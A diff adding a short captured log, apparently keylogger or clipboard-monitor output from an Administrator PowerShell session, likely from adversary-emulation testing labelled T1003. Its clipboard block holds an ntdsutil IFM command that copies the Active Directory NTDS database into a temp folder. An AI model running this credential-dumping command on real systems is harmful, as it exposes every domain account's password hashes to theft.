@@ -1,0 +1,22 @@
+[ PID: 2316 - C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe - Administrator: Windows PowerShell ]
+
+
+[ 2022-08-31 17:47:00 ]
+-cl[TAB]
+
+
+=================== BEGIN CLIPBOARD ===================
+mkdir C:\Windows\Temp\ntds_T1003
+ntdsutil "ac i ntds" "ifm" "create full C:\Windows\Temp\ntds_T1003" q q
+==================== END CLIPBOARD ====================
+
+
+
+
+=================== BEGIN CLIPBOARD ===================
+
+==================== END CLIPBOARD ====================
+
+
+[ 2022-08-31 17:48:41 ]
+op
